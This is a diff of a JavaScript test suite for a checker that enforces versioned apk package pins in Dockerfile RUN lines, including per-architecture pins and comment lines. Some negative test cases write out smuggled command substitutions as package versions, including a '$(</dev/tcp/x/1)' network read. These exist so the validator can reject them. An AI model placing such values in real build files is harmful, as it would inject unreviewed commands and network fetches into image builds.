@@ -966,9 +966,7 @@ function releaseDockerfileRunViolations(source, buildArgs, targetName) {
 // The pins of each apk add in a Dockerfile: the shared ones, which every
 // architecture installs, and those that one target architecture installs.
 function apkInstalls(source) {
-  // Docker continues a line whose backslash only blanks follow.
-  const logicalLines = source.replace(/\\[ \t]*\r?\n[ \t]*/g, ' ')
-  return [...logicalLines.matchAll(/^RUN[ \t]+([^\n]*)/gm)].flatMap(([, command]) => {
+  return dockerfileInstructions(source).filter(({ name }) => name === 'RUN').flatMap(({ args: command }) => {
     const pins = architecturePins(command)
     if (pins) return [pins]
     const packages = /^apk add --no-cache[ \t]+(.*)$/.exec(command)?.[1]
@@ -2574,7 +2572,7 @@ test('the apk pin check compares a pin per architecture only with its own index'
 })
 
 test('the runtime stage may pin packages per architecture only in the documented form', async (t) => {
-  const { newVersion, oldVersion, busybox, others, lines, withLines, perArchitecture, singlePin } = busyboxSplit()
+  const { newVersion, oldVersion, busybox, others, lines, withLines, perArchitecture, singlePin, mirror } = busyboxSplit()
   const buildArgs = releaseImageBuildArgs()
   const violations = (source, args = buildArgs) => releaseDockerfileRunViolations(source, args)
   assert.deepEqual(violations(singlePin(newVersion)), [])
@@ -2599,6 +2597,17 @@ test('the runtime stage may pin packages per architecture only in the documented
   const zlib = others.find((pin) => pin.startsWith('zlib='))
   const withoutArg = lines.replace('ARG TARGETARCH\n', '')
   const edited = (...change) => withLines(lines.replace(...change))
+
+  // Docker drops a comment line inside a RUN, so it changes nothing.
+  const withComment = (source) => source.replace(/^ {6}arm64\) set --/m, '# aarch64 is behind.\n$&')
+  const commented = withComment(perArchitecture)
+  assert.notEqual(commented, perArchitecture)
+  assert.deepEqual(violations(commented), [])
+  assertBusyboxPinsTogether(commented)
+  assert.deepEqual(apkInstalls(commented), apkInstalls(perArchitecture))
+  const accepted = await check(await mirror(t, newVersion, oldVersion), commented)
+  assert.equal(accepted.status, 0, accepted.stderr)
+
   for (const [name, source, expected] of [
     ['an unknown architecture', edited('arm64) set', 'riscv64) set'), /expected arm64\) but found riscv64\)/],
     ['an additional architecture', edited('      *) echo "no apk', `      riscv64) set -- ${busybox(oldVersion).join(' ')} ;; \\\n      *) echo "no apk`), /expected \*\) but found riscv64\)/],
@@ -2608,6 +2617,8 @@ test('the runtime stage may pin packages per architecture only in the documented
     ['no pin for either architecture', edited(/(?:amd64|arm64)\) set -- [^;]*/g, (arm) => arm.slice(0, arm.indexOf('--') + 3)), /same apk packages in the same order/],
     ['an unpinned package', edited(`ssl_client=${oldVersion}`, 'ssl_client'), /apk package ssl_client must be pinned to a version/],
     ['a command as a pin', edited(`ssl_client=${oldVersion}`, '$(npm ci)'), /apk package \$\(npm must be pinned to a version/],
+    ['an unpinned package after a comment line', withComment(edited(`ssl_client=${oldVersion}`, 'ssl_client')), /apk package ssl_client must be pinned to a version/],
+    ['a command as a version after a comment line', withComment(edited(`ssl_client=${oldVersion}`, 'ssl_client=$(</dev/tcp/x/1)')), /apk package ssl_client=\$\(<\/dev\/tcp\/x\/1\) must be pinned to a version/],
     ['a package of one architecture only', edited(` ssl_client=${oldVersion}`, ''), /same apk packages in the same order/],
     ['a package that one architecture pins twice', edited(`ssl_client=${newVersion}`, `busybox=${newVersion}`), /apk package busybox is pinned more than once/],
     ['a package that is also in the shared list', perArchitecture.replace(zlib, `${zlib} ssl_client=${newVersion}`), /apk package ssl_client is pinned more than once/],
@@ -2628,8 +2639,11 @@ test('the runtime stage may pin packages per architecture only in the documented
     assert.match(result.stderr, expected, name)
     assert.doesNotMatch(result.stderr, /could not download/, name)
   }
-  assert.ok(violations(perArchitecture.replace(`ssl_client=${oldVersion}`, 'ssl_client')).some((run) => run.stage === '#apk-pins'),
+  for (const source of [perArchitecture, commented]) {
+    assert.deepEqual(violations(source.replace(`ssl_client=${oldVersion}`, 'ssl_client')).filter(({ stage }) => stage === '#apk-pins')
+      .map(({ command }) => command.split('\n')[0]), ['apk package ssl_client must be pinned to a version'],
     'an unpinned package must fail with a pin-specific finding')
+  }
 
   // Only the workflow test knows which packages and commands were reviewed.
   for (const [name, source] of [
